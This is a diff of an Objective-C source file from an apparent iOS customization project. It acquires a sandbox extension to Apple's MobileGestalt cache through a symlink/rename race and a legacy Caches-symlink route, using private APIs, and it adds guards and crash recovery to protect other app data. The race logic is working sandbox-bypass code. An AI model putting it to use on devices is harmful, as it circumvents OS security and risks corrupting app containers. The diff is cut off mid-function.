@@ -2,11 +2,18 @@
 //
 //  CacheTokenAccess.m
 //  Splork
+//
+//  Samae integration: keeps the latest unified acquisition route
+//  (LiveContainer protection, crash-recoverable App Group race, legacy
+//  Caches-symlink path). The standalone Splork read/test/write/restore PoC
+//  helpers are intentionally omitted; Samae reads and writes through
+//  MobileGestaltStore after the scope is consumed.
 
 #import "CacheTokenAccess.h"
 #import "Hotd0gShim.h"
 
 #import <dlfcn.h>
+#import <objc/message.h>
 #import <errno.h>
 #import <pthread.h>
 #import <stdarg.h>
@@ -20,22 +27,16 @@ static NSString *const kMGContainer =
     @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache";
 static NSString *const kMGCaches =
     @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches";
-static NSString *const kMGPlist =
-    @"/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches/com.apple.MobileGestalt.plist";
 static NSString *const kMGAppGroupParent =
     @"/private/var/mobile/Containers/Shared/AppGroup";
-static NSString *const kMGRemoteKey = @"h63QSdBCiT/z0WU6rdQv6Q";
 
-static void MLog(NSMutableArray<NSString *> *lines, NSString *format, ...) NS_FORMAT_FUNCTION(2, 3);
-static void MLog(NSMutableArray<NSString *> *lines, NSString *format, ...) {
+static void MLog(NSMutableArray<NSString *> * _Nullable lines, NSString *format, ...) NS_FORMAT_FUNCTION(2, 3);
+static void MLog(NSMutableArray<NSString *> * _Nullable lines, NSString *format, ...) {
     va_list arguments;
     va_start(arguments, format);
     NSString *line = [[NSString alloc] initWithFormat:format arguments:arguments];
     va_end(arguments);
-    NSLog(@"[cache] %@", line);
-    fprintf(stdout, "[cache] %s\n", line.UTF8String ?: "");
-    fflush(stdout);
-    [lines addObject:line];
+    if (lines) [lines addObject:line];
 }
 
 typedef struct {
@@ -49,7 +50,6 @@ typedef struct {
     char *(*c_tok)(void *);
     const char *(*o_path)(void *);
     int64_t (*consume)(const char *);
-    int (*release)(int64_t);
 } MGAPI;
 
 static MGAPI gAPI;
@@ -79,7 +79,6 @@ static BOOL MGLoadAPI(void) {
             gAPI.o_path = dlsym(library, "container_object_get_path");
         }
         gAPI.consume = dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
-        gAPI.release = dlsym(RTLD_DEFAULT, "sandbox_extension_release");
         gAPILoaded = gAPI.q_create && gAPI.q_free && gAPI.set_class && gAPI.set_groups &&
                      gAPI.set_flags && gAPI.set_part && gAPI.q_iter && gAPI.c_tok &&
                      gAPI.o_path && gAPI.consume;
@@ -211,6 +210,148 @@ static void MGRestoreCachesSymlink(NSString *container, NSString *backup) {
     }
 }
 
+static NSString *MGCanonicalPath(NSString *path) {
+    if (![path isKindOfClass:NSString.class] || !path.length) return @"";
+    NSString *p = [path stringByStandardizingPath];
+    if ([p hasPrefix:@"/var/"]) p = [@"/private" stringByAppendingString:p];
+    while (p.length > 1 && [p hasSuffix:@"/"]) p = [p substringToIndex:p.length - 1];
+    return p;
+}
+
+static BOOL MGLiveContainerDetected(void) {
+    if (getenv("LC_HOME_PATH") != NULL) return YES;
+    if (NSClassFromString(@"LCSharedUtils") != nil) return YES;
+    SEL sel = NSSelectorFromString(@"lcAppGroupPath");
+    if ([NSUserDefaults respondsToSelector:sel]) return YES;
+    return NO;
+}
+
+static NSString * _Nullable MGLiveContainerActiveGroup(void) {
+    Class lcSharedUtils = NSClassFromString(@"LCSharedUtils");
+    SEL sel = NSSelectorFromString(@"appGroupID");
+    if (!lcSharedUtils || ![lcSharedUtils respondsToSelector:sel]) return nil;
+    id value = ((id (*)(id, SEL))objc_msgSend)((id)lcSharedUtils, sel);
+    if (![value isKindOfClass:NSString.class]) return nil;
+    NSString *group = (NSString *)value;
+    if (!group.length || [group isEqualToString:@"Unknown"]) return nil;
+    return group;
+}
+
+static NSString * _Nullable MGLiveContainerAppGroupPath(void) {
+    SEL sel = NSSelectorFromString(@"lcAppGroupPath");
+    if (![NSUserDefaults respondsToSelector:sel]) return nil;
+    id value = ((id (*)(id, SEL))objc_msgSend)((id)NSUserDefaults.class, sel);
+    if (![value isKindOfClass:NSString.class]) return nil;
+    NSString *path = (NSString *)value;
+    return path.length ? path : nil;
+}
+
+static BOOL MGPlistContainsHostCertKeys(NSString *path) {
+    NSData *data = [NSData dataWithContentsOfFile:path];
+    if (!data.length) return NO;
+    id plist = [NSPropertyListSerialization propertyListWithData:data options:NSPropertyListImmutable format:NULL error:nil];
+    if (![plist isKindOfClass:NSDictionary.class]) return NO;
+    NSDictionary *dict = (NSDictionary *)plist;
+    for (NSString *key in @[@"LCCertificateData", @"LCCertificatePassword"]) {
+        if (dict[key] != nil) return YES;
+    }
+    return NO;
+}
+
+static BOOL MGProtectedAppGroup(NSString *group, NSString * _Nullable containerPath) {
+    NSString *lowerGroup = group.lowercaseString ?: @"";
+    if ([lowerGroup containsString:@"livecontainer"]) return YES;
+    BOOL inLC = MGLiveContainerDetected();
+    if (!inLC && ([lowerGroup containsString:@"sidestore"] || [lowerGroup containsString:@"altstore"])) return YES;
+    NSString *lcGroup = MGLiveContainerActiveGroup();
+    if (lcGroup.length && [group isEqualToString:lcGroup]) return YES;
+
+    NSString *canonical = MGCanonicalPath(containerPath);
+    NSString *lcPath = MGCanonicalPath(MGLiveContainerAppGroupPath());
+    if (lcPath.length && canonical.length &&
+        ([canonical isEqualToString:lcPath] || [canonical hasPrefix:[lcPath stringByAppendingString:@"/"]])) {
+        return YES;
+    }
+    if (!canonical.length) return NO;
+
+    NSString *home = MGCanonicalPath(NSHomeDirectory());
+    NSString *bundle = MGCanonicalPath(NSBundle.mainBundle.bundlePath);
+    NSString *prefix = [canonical stringByAppendingString:@"/"];
+    if ((home.length && ([home isEqualToString:canonical] || [home hasPrefix:prefix])) ||
+        (bundle.length && ([bundle isEqualToString:canonical] || [bundle hasPrefix:prefix]))) {
+        return YES;
+    }
+
+    NSFileManager *fm = NSFileManager.defaultManager;
+    for (NSString *marker in @[@"LiveContainer", @"Apps", @"Database"]) {
+        if ([fm fileExistsAtPath:[canonical stringByAppendingPathComponent:marker]]) return YES;
+    }
+    NSString *prefsDir = [canonical stringByAppendingPathComponent:@"Library/Preferences"];
+    NSString *groupPlist = [prefsDir stringByAppendingPathComponent:[group stringByAppendingString:@".plist"]];
+    if (MGPlistContainsHostCertKeys(groupPlist)) return YES;
+    NSArray<NSString *> *prefFiles = [fm contentsOfDirectoryAtPath:prefsDir error:nil];
+    for (NSString *name in prefFiles) {
+        if (![name hasSuffix:@".plist"]) continue;
+        if (MGPlistContainsHostCertKeys([prefsDir stringByAppendingPathComponent:name])) return YES;
+        if (inLC) return YES;
+    }
+
+    if (inLC) {
+        NSArray<NSString *> *rootEntries = [fm contentsOfDirectoryAtPath:canonical error:nil];
+        for (NSString *name in rootEntries) {
+            if ([name isEqualToString:@".com.apple.mobile_container_manager.metadata.plist"]) continue;
+            if ([name isEqualToString:@"GestaltX"] || [name isEqualToString:@"Splork"]) continue;
+            NSString *item = [canonical stringByAppendingPathComponent:name];
+            BOOL isDir = NO;
+            if (![fm fileExistsAtPath:item isDirectory:&isDir]) continue;
+            if ([name isEqualToString:@"Library"]) {
+                NSArray<NSString *> *libraryEntries = [fm contentsOfDirectoryAtPath:item error:nil];
+                for (NSString *libName in libraryEntries) {
+                    if ([libName isEqualToString:@"Caches"]) continue;
+                    NSString *libItem = [item stringByAppendingPathComponent:libName];
+                    if ([libName isEqualToString:@"Preferences"]) {
+                        NSArray<NSString *> *prefs = [fm contentsOfDirectoryAtPath:libItem error:nil];
+                        if (prefs.count == 0) continue;
+                        return YES;
+                    }
+                    BOOL libIsDir = NO;
+                    if ([fm fileExistsAtPath:libItem isDirectory:&libIsDir] && libIsDir) {
+                        NSArray<NSString *> *sub = [fm contentsOfDirectoryAtPath:libItem error:nil];
+                        if (sub.count == 0) continue;
+                    }
+                    return YES;
+                }
+                continue;
+            }
+            if (isDir) {
+                NSArray<NSString *> *contents = [fm contentsOfDirectoryAtPath:item error:nil];
+                if (contents.count == 0) continue;
+            }
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static BOOL MGLegacyNeedsRace(void) {
+    NSOperatingSystemVersion os = NSProcessInfo.processInfo.operatingSystemVersion;
+    return (os.majorVersion > 27) || (os.majorVersion == 27 && os.minorVersion >= 3);
+}
+
+static BOOL MGLegacyProtectedGroupAllowed(NSString *group, NSString * _Nullable containerPath) {
+    if (!MGProtectedAppGroup(group, containerPath)) return YES;
+    if (MGLegacyNeedsRace()) return NO;
+    if (!MGLiveContainerDetected()) return NO;
+    NSString *lcGroup = MGLiveContainerActiveGroup();
+    if (!lcGroup.length || ![group isEqualToString:lcGroup]) return NO;
+    if (containerPath.length) {
+        NSString *lcPath = MGCanonicalPath(MGLiveContainerAppGroupPath());
+        NSString *canonical = MGCanonicalPath(containerPath);
+        if (!lcPath.length || !canonical.length || ![canonical isEqualToString:lcPath]) return NO;
+    }
+    return YES;
+}
+
 static NSArray<NSString *> *MGUsableAppGroups(void) {
     NSMutableArray<NSString *> *signedGroups = [NSMutableArray array];
     void *security = dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_LAZY | RTLD_LOCAL);
@@ -255,9 +396,11 @@ static NSArray<NSString *> *MGUsableAppGroups(void) {
             }
         }
     }
+    NSString *lcActiveGroup = MGLiveContainerActiveGroup();
     NSMutableArray<NSString *> *usable = [NSMutableArray array];
     for (NSString *group in signedGroups) {
         if ([group hasPrefix:@"group."] &&
+            (!lcActiveGroup || ![group isEqualToString:lcActiveGroup]) &&
             [NSFileManager.defaultManager containerURLForSecurityApplicationGroupIdentifier:group]) {
             [usable addObject:group];
         }
@@ -298,6 +441,9 @@ static void *MGQueryThread(void *argument) {
             gRacePaths = @[];
             gRaceTokens = @[];
             gRaceCount = 0;
+            gRaceStart = MGNowUs();
+            gRaceEnd = gRaceStart;
+            gRaceGo = 1;
             return NULL;
         }
         gAPI.set_class(query, 7);
@@ -327,25 +473,158 @@ static void *MGQueryThread(void *argument) {
     return NULL;
 }
 
+static BOOL MGMergeDirectoryContents(NSString *sourceDir, NSString *destDir) {
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSArray<NSString *> *entries = [fm contentsOfDirectoryAtPath:sourceDir error:nil];
+    if (!entries) return NO;
+    NSError *error = nil;
+    [fm createDirectoryAtPath:destDir withIntermediateDirectories:YES attributes:nil error:&error];
+    if (error) return NO;
+    BOOL allMoved = YES;
+    for (NSString *name in entries) {
+        NSString *src = [sourceDir stringByAppendingPathComponent:name];
+        NSString *dst = [destDir stringByAppendingPathComponent:name];
+        struct stat srcSt, dstSt;
+        if (lstat(src.fileSystemRepresentation, &srcSt) != 0) { allMoved = NO; continue; }
+        if (lstat(dst.fileSystemRepresentation, &dstSt) == 0) {
+            if (S_ISDIR(srcSt.st_mode) && S_ISDIR(dstSt.st_mode)) {
+                if (!MGMergeDirectoryContents(src, dst)) allMoved = NO;
+                continue;
+            }
+            if (S_ISDIR(dstSt.st_mode)) {
+                if (![fm removeItemAtPath:dst error:nil]) { allMoved = NO; continue; }
+            } else {
+                unlink(dst.fileSystemRepresentation);
+            }
+        }
+        if (rename(src.fileSystemRepresentation, dst.fileSystemRepresentation) != 0) {
+            NSError *moveError = nil;
+            if (![fm moveItemAtPath:src toPath:dst error:&moveError]) {
+                MLog(nil, @"restore move failed %@ -> %@: %@", src, dst, moveError.localizedDescription ?: @"unknown");
+                allMoved = NO;
+            }
+        }
+    }
+    return allMoved;
+}
+
+static NSString *MGSwapBackupPath(NSString *containerPath) {
+    if (!containerPath.length) return @"";
+    return [kMGAppGroupParent stringByAppendingPathComponent:
+            [NSString stringWithFormat:@".splork_swap_backup_%@", containerPath.lastPathComponent]];
+}
+
+static BOOL MGRestoreSwapBackupInternal(NSString *containerPath, BOOL logRestore) {
+    if (!containerPath.length) return YES;
+    NSString *backup = MGSwapBackupPath(containerPath);
+    struct stat backupSt, containerSt;
+    if (lstat(backup.fileSystemRepresentation, &backupSt) != 0) return YES;
+    if (!S_ISDIR(backupSt.st_mode)) {
+        MLog(nil, @"swap backup is not a directory: %@", backup);
+        return NO;
+    }
+    BOOL exists = lstat(containerPath.fileSystemRepresentation, &containerSt) == 0;
+    if (exists && S_ISLNK(containerSt.st_mode)) {
+        if (unlink(containerPath.fileSystemRepresentation) != 0) return NO;
+        exists = NO;
+    }
+    if (!exists) {
+        if (rename(backup.fileSystemRepresentation, containerPath.fileSystemRepresentation) == 0) {
+            if (logRestore) MLog(nil, @"swap recovery restored %@", containerPath);
+            return YES;
+        }
+        NSError *moveError = nil;
+        if ([[NSFileManager defaultManager] moveItemAtPath:backup toPath:containerPath error:&moveError]) {
+            if (logRestore) MLog(nil, @"swap recovery moved backup to %@", containerPath);
+            return YES;
+        }
+        MLog(nil, @"swap recovery restore failed %@ -> %@: %@", backup, containerPath,
+             moveError.localizedDescription ?: @"unknown");
+        return NO;
+    }
+    if (!S_ISDIR(containerSt.st_mode)) return NO;
+    BOOL merged = MGMergeDirectoryContents(backup, containerPath);
+    if (!merged) return NO;
+    [[NSFileManager defaultManager] removeItemAtPath:backup error:nil];
+    if (logRestore) MLog(nil, @"swap recovery merged backup into %@", containerPath);
+    return YES;
+}
+
+static BOOL MGRestoreSwapBackup(NSString *containerPath) {
+    return MGRestoreSwapBackupInternal(containerPath, YES);
+}
+
+static BOOL MGRestoreSwapBackupQuiet(NSString *containerPath) {
+    return MGRestoreSwapBackupInternal(containerPath, NO);
+}
+
+static void MGRecoverPendingSwapBackups(void) {
+    NSArray<NSString *> *entries = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:kMGAppGroupParent error:nil];
+    if (!entries) return;
+    for (NSString *name in entries) {
+        if (![name hasPrefix:@".splork_swap_backup_"]) continue;
+        NSString *containerName = [name substringFromIndex:[@".splork_swap_backup_" length]];
+        if (!containerName.length || [containerName containsString:@"/"]) continue;
+        MGRestoreSwapBackup([kMGAppGroupParent stringByAppendingPathComponent:containerName]);
+    }
+}
+
+static void MGRecoverStaleCachesBackup(NSString *containerPath) {
+    if (!containerPath.length) return;
+    NSString *library = [containerPath stringByAppendingPathComponent:@"Library"];
+    NSString *caches = [library stringByAppendingPathComponent:@"Caches"];
+    NSString *backup = [caches stringByAppendingString:@".mgpoc_bak"];
+    struct stat st;
+    if (lstat(caches.fileSystemRepresentation, &st) == 0 && S_ISLNK(st.st_mode)) {
+        unlink(caches.fileSystemRepresentation);
+    }
+    if (lstat(backup.fileSystemRepresentation, &st) == 0) {
+        if (lstat(caches.fileSystemRepresentation, &st) != 0) {
+            rename(backup.fileSystemRepresentation, caches.fileSystemRepresentation);
+        } else if (S_ISDIR(st.st_mode)) {
+            NSString *old = [library stringByAppendingPathComponent:
+                             [NSString stringWithFormat:@".mgpoc_oldbak_%d", getpid()]];
+            rename(backup.fileSystemRepresentation, old.fileSystemRepresentation);
+        }
+    }
+}
+
 static int64_t MGRaceTokenForGroup(NSString *group, NSMutableArray<NSString *> *lines,
                                    NSMutableDictionary<NSString *, id> *info) {
+    if (MGProtectedAppGroup(group, nil)) {
+        MLog(lines, @"race refused protected group=%@", group);
+        return -1;
+    }
     NSString *container = MGContainerPath(group);
-    MLog(lines, @"race group=%@ P=%@", group, container ?: @"-");
     if (!container.length) return -1;
+    if (MGProtectedAppGroup(group, container)) {
+        MLog(lines, @"race refused protected container=%@ group=%@", container, group);
+        return -1;
+    }
+    if (!MGRestoreSwapBackup(container)) return -1;
+    MGRecoverStaleCachesBackup(container);
+    MLog(lines, @"race group=%@ P=%@", group, container);
     const uint64_t flags = 0xA300000000ULL; // includePath|includeInfo|includeCreator|type3
+    NSString *backup = MGSwapBackupPath(container);
+    // 1.2.0-style race: sweep 0..240 us in 2 us steps with jitter.
     for (int attempt = 0; attempt < 120; attempt++) {
-        if (!container.length) {
-            container = MGContainerPath(group);
-            if (!container.length) break;
+        struct stat current;
+        if (lstat(container.fileSystemRepresentation, &current) != 0 || !S_ISDIR(current.st_mode)) {
+            MLog(lines, @"race attempt%d aborted: container is not a real directory: %@", attempt, container);
+            return -1;
+        }
+        if (lstat(backup.fileSystemRepresentation, &current) == 0 && !MGRestoreSwapBackup(container)) {
+            MLog(lines, @"race attempt%d aborted: stale backup recovery failed", attempt);
+            return -1;
         }
         MGEnsureRealCaches(container);
         int delay = attempt * 2 + (int)arc4random_uniform(2);
         NSString *symbolic = [kMGAppGroupParent stringByAppendingPathComponent:
-                              [NSString stringWithFormat:@".mgpoc_sw_%d_%d", getpid(), attempt]];
-        NSString *temporary = [kMGAppGroupParent stringByAppendingPathComponent:
-                               [NSString stringWithFormat:@".mgpoc_tp_%d_%d", getpid(), attempt]];
-        unlink(symbolic.fileSystemRepresentation);
-        rmdir(temporary.fileSystemRepresentation);
+                              [NSString stringWithFormat:@".splork_sw_%d_%d", getpid(), attempt]];
+        struct stat linkTmp;
+        if (lstat(symbolic.fileSystemRepresentation, &linkTmp) == 0 && S_ISLNK(linkTmp.st_mode)) {
+            unlink(symbolic.fileSystemRepresentation);
+        }
         if (symlink(kMGContainer.fileSystemRepresentation, symbolic.fileSystemRepresentation) != 0) {
             MLog(lines, @"race attempt%d symlink failed errno=%d", attempt, errno);
             break;
@@ -360,7 +639,6 @@ static int64_t MGRaceTokenForGroup(NSString *group, NSMutableArray<NSString *> *
         gRaceCount = -1;
         pthread_t thread;
         if (pthread_create(&thread, NULL, MGQueryThread, NULL) != 0) {
-            MLog(lines, @"race attempt%d pthread_create failed", attempt);
             unlink(symbolic.fileSystemRepresentation);
             break;
         }
@@ -368,7 +646,7 @@ static int64_t MGRaceTokenForGroup(NSString *group, NSMutableArray<NSString *> *
         double deadline = gRaceStart + delay;
         while (MGNowUs() < deadline) {}
         errno = 0;
-        int moved = rename(container.fileSystemRepresentation, temporary.fileSystemRepresentation);
+        int moved = rename(container.fileSystemRepresentation, backup.fileSystemRepresentation);
         int movedError = errno;
         int linked = -1;
         int linkError = 0;
@@ -378,14 +656,42 @@ static int64_t MGRaceTokenForGroup(NSString *group, NSMutableArray<NSString *> *
             linkError = errno;
         }
         pthread_join(thread, NULL);
-        if (linked == 0) {
-            rename(container.fileSystemRepresentation, symbolic.fileSystemRepresentation);
-            rename(temporary.fileSystemRepresentation, container.fileSystemRepresentation);
-        } else if (moved == 0) {
-            rename(temporary.fileSystemRepresentation, container.fileSystemRepresentation);
+
+        BOOL cleanupOK = YES;
+        if (moved == 0) {
+            if (linked == 0) {
+                struct stat installedSt;
+                if (lstat(container.fileSystemRepresentation, &installedSt) == 0) {
+                    if (S_ISLNK(installedSt.st_mode)) {
+                        if (unlink(container.fileSystemRepresentation) != 0) cleanupOK = NO;
+                    } else {
+                        MLog(lines, @"race attempt%d container was replaced by another object; refusing to delete", attempt);
+                        cleanupOK = NO;
+                    }
+                } else if (errno != ENOENT) {
+                    cleanupOK = NO;
+                }
+            }
+            struct stat symbolSt;
+            if (lstat(symbolic.fileSystemRepresentation, &symbolSt) == 0 && S_ISLNK(symbolSt.st_mode)) {
+                unlink(symbolic.fileSystemRepresentation);
+            }
+            if (!MGRestoreSwapBackupQuiet(container)) cleanupOK = NO;
+        } else {
+            struct stat symbolSt;
+            if (lstat(symbolic.fileSystemRepresentation, &symbolSt) == 0 && S_ISLNK(symbolSt.st_mode)) {
+                unlink(symbolic.fileSystemRepresentation);
+            }
         }
-        unlink(symbolic.fileSystemRepresentation);
-        rmdir(temporary.fileSystemRepresentation);
+        if (!cleanupOK) {
+            MLog(lines, @"race attempt%d cleanup failed; backup kept at %@", attempt, backup);
+            return -1;
+        }
+        struct stat restoredSt;
+        if (lstat(container.fileSystemRepresentation, &restoredSt) != 0 || !S_ISDIR(restoredSt.st_mode)) {
+            MLog(lines, @"race attempt%d container was not restored; stopping", attempt);
+            return -1;
+        }
 
         NSArray<NSString *> *paths = gRacePaths ?: @[];
         NSArray<NSString *> *tokens = gRaceTokens ?: @[];
@@ -422,14 +728,26 @@ static int64_t MGRaceTokenForGroup(NSString *group, NSMutableArray<NSString *> *
             return -1;
         }
         if (!found || count < 1) {
-            NSString *orphan = [kMGAppGroupParent stringByAppendingPathComponent:
-                                [NSString stringWithFormat:@".mgpoc_orphan_%d_%d", getpid(), attempt]];
-            errno = 0;
-            int hidden = rename(container.fileSystemRepresentation, orphan.fileSystemRepresentation);
-            MLog(lines, @"race attempt%d verify-miss hide=%d errno=%d", attempt, hidden, errno);
-            NSString *recovered = MGContainerPath(group);
-            if (!recovered.length) break;
-            container = recovered;
+            MLog(lines, @"race attempt%d verify miss; retrying without moving container away", attempt);
+            NSString *refreshed = MGContainerPath(group);
+            if (!refreshed.length) {
+                MLog(lines, @"race attempt%d verify miss; could not resolve current container", attempt);
+                return -1;
+            }
+            if (![refreshed isEqualToString:container]) {
+                if (MGProtectedAppGroup(group, refreshed)) {
+                    MLog(lines, @"race attempt%d container drifted to protected path %@; stopping", attempt, refreshed);
+                    return -1;
+                }
+                MLog(lines, @"race attempt%d containerPath switched %@ -> %@", attempt, container, refreshed);
+                container = refreshed;
+                backup = MGSwapBackupPath(container);
+                if (!MGRestoreSwapBackup(container)) {
+                    MLog(lines, @"race attempt%d new container pending backup recovery failed", attempt);
+                    return -1;
+                }
+                MGRecoverStaleCachesBackup(container);
+            }
         }
     }
     return -1;
@@ -437,17 +755,44 @@ static int64_t MGRaceTokenForGroup(NSString *group, NSMutableArray<NSString *> *
 
 static int64_t MGLegacyTokenForGroup(NSString *group, NSMutableArray<NSString *> *lines,
                                      NSMutableDictionary<NSString *, id> *info) {
+    if (MGProtectedAppGroup(group, nil) && !MGLegacyProtectedGroupAllowed(group, nil)) {
+        MLog(lines, @"legacy refused protected group=%@", group);
+        return -1;
+    }
     NSString *container = MGContainerPath(group);
     if (!container.length) return -1;
+    if (MGProtectedAppGroup(group, container) && !MGLegacyProtectedGroupAllowed(group, container)) {
+        MLog(lines, @"legacy refused protected container=%@ group=%@", container, group);
+        return -1;
+    }
+    if (MGProtectedAppGroup(group, container)) {
+        MLog(lines, @"legacy allowed LiveContainer Caches-only route group=%@ container=%@", group, container);
+    }
+    if (!MGRestoreSwapBackup(container)) return -1;
+    MGRecoverStaleCachesBackup(container);
     MGEnsureRealCaches(container);
     NSString *backup = nil;
     if (!MGEnterCachesSymlink(container, &backup, lines)) return -1;
-    NSArray<NSString *> *tokens = nil;
-    NSArray<NSString *> *paths = MGQuery(group, 3, 0x8100000000ULL, &tokens);
-    NSString *token = (tokens.count && tokens.firstObject.length) ? tokens.firstObject : nil;
+    // iOS 26.x uses alternate high query flag bits (0x0800000000 family)
+    // instead of 0x8000000000; try the standard 27.x flags first, then the
+    // iOS 26 variants.
+    const uint64_t flagCandidates[] = {0x8100000000ULL, 0x0900000000ULL, 0x0800000000ULL};
+    NSArray<NSString *> *paths = @[];
+    NSString *token = nil;
+    uint64_t usedFlags = 0;
+    for (size_t flagIndex = 0; flagIndex < sizeof(flagCandidates) / sizeof(flagCandidates[0]); flagIndex++) {
+        uint64_t flags = flagCandidates[flagIndex];
+        NSArray<NSString *> *tokens = nil;
+        paths = MGQuery(group, 3, flags, &tokens);
+        token = (tokens.count && tokens.firstObject.length) ? tokens.firstObject : nil;
+        MLog(lines, @"legacy query flags=0x%llx group=%@ count=%lu tok=%d",
+             (unsigned long long)flags, group, (unsigned long)paths.count, token ? 1 : 0);
+        if (token.length) {
+            usedFlags = flags;
+            break;
+        }
+    }
     MGRestoreCachesSymlink(container, backup);
-    MLog(lines, @"legacy query group=%@ count=%lu tok=%d", group,
-         (unsigned long)paths.count, token ? 1 : 0);
     if (!token.length) return -1;
     NSString *tokenPath = MGTokenPath(token);
     if (![tokenPath hasPrefix:kMGCaches]) {
@@ -460,10 +805,12 @@ static int64_t MGLegacyTokenForGroup(NSString *group, NSMutableArray<NSString *>
         return -1;
     }
     info[@"legacyWin"] = @YES;
+    info[@"legacyFlags"] = @(usedFlags);
     return handle;
 }
 
-/// Returns a consumed MobileGestalt Caches scope handle or -1. Caller releases it.
+/// Returns a consumed MobileGestalt Caches scope handle or -1. The caller holds
+/// it for the lifetime of the process.
 static int64_t MAAcquireToken(NSMutableArray<NSString *> *lines, NSMutableDictionary<NSString *, id> *info) {
     if (!MGLoadAPI()) {
         MLog(lines, @"container manager symbols unavailable");
@@ -471,42 +818,68 @@ static int64_t MAAcquireToken(NSMutableArray<NSString *> *lines, NSMutableDictio
     }
     NSArray<NSString *> *groups = MGUsableAppGroups();
     info[@"groups"] = groups;
+    NSMutableArray<NSString *> *safeGroups = [NSMutableArray array];
+    NSMutableArray<NSString *> *protectedGroups = [NSMutableArray array];
+    for (NSString *group in groups) {
+        NSString *container = MGContainerPath(group) ?: @"";
+        if (MGProtectedAppGroup(group, container)) {
+            [protectedGroups addObject:group];
+            MLog(lines, @"refusing protected App Group %@ (%@) to protect LiveContainer/app data", group, container.length ? container : @"-");
+        } else {
+            [safeGroups addObject:group];
+        }
+    }
     NSOperatingSystemVersion os = NSProcessInfo.processInfo.operatingSystemVersion;
     BOOL needRace = (os.majorVersion > 27) || (os.majorVersion == 27 && os.minorVersion >= 3);
     info[@"os"] = [NSString stringWithFormat:@"%ld.%ld.%ld", (long)os.majorVersion, (long)os.minorVersion, (long)os.patchVersion];
     info[@"mode"] = needRace ? @"race" : @"legacy";
-    MLog(lines, @"unified cache: os=%@ mode=%@ groups=%@", info[@"os"], info[@"mode"],
-         groups.count ? [groups componentsJoinedByString:@","] : @"-");
-    if (!groups.count) {
-        MLog(lines, @"no usable signed App Group (sign with an App Group entitlement)");
+    NSMutableArray<NSString *> *legacyGroups = [safeGroups mutableCopy];
+    if (!needRace && MGLiveContainerDetected()) {
+        NSString *lcGroup = MGLiveContainerActiveGroup();
+        NSString *lcPath = MGCanonicalPath(MGLiveContainerAppGroupPath());
+        NSString *actualPath = lcGroup.length ? MGCanonicalPath(MGContainerPath(lcGroup) ?: @"") : @"";
+        if (lcGroup.length && ![legacyGroups containsObject:lcGroup] &&
+            lcPath.length && actualPath.length && [actualPath isEqualToString:lcPath]) {
+            [legacyGroups addObject:lcGroup];
+            MLog(lines, @"legacy route: allowing LiveContainer active App Group %@ for Caches-only swap on iOS < 27.3", lcGroup);
+        }
+    }
+    if (protectedGroups.count) info[@"protectedGroups"] = protectedGroups;
+    if (safeGroups.count) info[@"safeGroups"] = safeGroups;
+    if (!legacyGroups.count) {
+        MLog(lines, @"no usable signed App Group for mode=%@ (protected=%@)", info[@"mode"],
+             protectedGroups.count ? [protectedGroups componentsJoinedByString:@","] : @"-");
+        info[@"error"] = MGLiveContainerDetected() ? @"livecontainer_blocked" : @"no_group";
         return -1;
     }
-    NSString *group = groups.firstObject;
-    info[@"group"] = group;
+    info[@"groups"] = legacyGroups;
+    NSString *group = needRace ? safeGroups.firstObject : legacyGroups.firstObject;
+    info[@"group"] = group ?: @"-";
+    MLog(lines, @"unified cache: os=%@ mode=%@ groups=%@", info[@"os"], info[@"mode"],
+         legacyGroups.count ? [legacyGroups componentsJoinedByString:@","] : @"-");
 
     BOOL canRace = NO;
     if (needRace) {
-        if (!MGTestParentWrite(lines)) {
-            NSDictionary *grant = hd_photos_grant(kMGAppGroupParent);
-            BOOL ok = [grant[@"ok"] boolValue];
-            info[@"parentGrant"] = @(ok);
-            MLog(lines, @"hotd0g parent grant ok=%d token=%@ url=%@ error=%@", ok,
-                 grant[@"tokenClass"] ?: @"-", grant[@"url"] ?: @"-", grant[@"error"] ?: @"-");
-        }
+        NSDictionary *grant = hd_photos_grant(kMGAppGroupParent);
+        BOOL ok = [grant[@"ok"] boolValue];
+        info[@"parentGrant"] = @(ok);
+        MLog(lines, @"hotd0g parent grant ok=%d token=%@ url=%@ error=%@", ok,
+             grant[@"tokenClass"] ?: @"-", grant[@"url"] ?: @"-", grant[@"error"] ?: @"-");
         canRace = MGTestParentWrite(lines);
+        if (canRace) MGRecoverPendingSwapBackups();
     }
     info[@"canRace"] = @(canRace);
 
     int64_t handle = -1;
     if (needRace && canRace) {
-        for (NSString *candidate in groups) {
+        for (NSString *candidate in safeGroups) {
             handle = MGRaceTokenForGroup(candidate, lines, info);
             if (handle >= 0) break;
         }
     }
-    if (handle < 0) {
-        if (needRace) MLog(lines, @"race did not produce token; trying legacy symlink route");
-        for (NSString *candidate in groups) {
+    if (handle < 0 && !needRace) {
+        MLog(lines, @"race did not produce token; trying legacy symlink route");
+        for (NSString *candidate in legacyGroups) {
             handle = MGLegacyTokenForGroup(candidate, lines, info);
             if (handle >= 0) break;
         }
@@ -532,226 +905,4 @@ NSDictionary<NSString *, id> *hd_cache_acquire(void) {
     NSDictionary<NSString *, id> *result = [info copy];
     [MGLock() unlock];
     return result;
-}
-
-static void MGRelease(int64_t handle) {
-    if (handle >= 0 && gAPI.release) gAPI.release(handle);
-}
-
-static NSData * _Nullable MGReadAllFD(int fd) {
-    off_t size = lseek(fd, 0, SEEK_END);
-    if (size < 0 || lseek(fd, 0, SEEK_SET) < 0) return nil;
-    NSMutableData *data = [NSMutableData dataWithLength:(NSUInteger)size];
-    uint8_t *bytes = data.mutableBytes;
-    size_t offset = 0;
-    while (offset < (size_t)size) {
-        ssize_t n = pread(fd, bytes + offset, (size_t)size - offset, (off_t)offset);
-        if (n < 0) {
-            if (errno == EINTR) continue;
-            return nil;
-        }
-        if (n == 0) break;
-        offset += (size_t)n;
-    }
-    data.length = offset;
-    return data;
-}
-
-static BOOL MGPWriteAll(int fd, const void *buffer, size_t length) {
-    const uint8_t *bytes = buffer;
-    size_t offset = 0;
-    while (offset < length) {
-        ssize_t n = pwrite(fd, bytes + offset, length - offset, (off_t)offset);
-        if (n < 0) {
-            if (errno == EINTR) continue;
-            return NO;
-        }
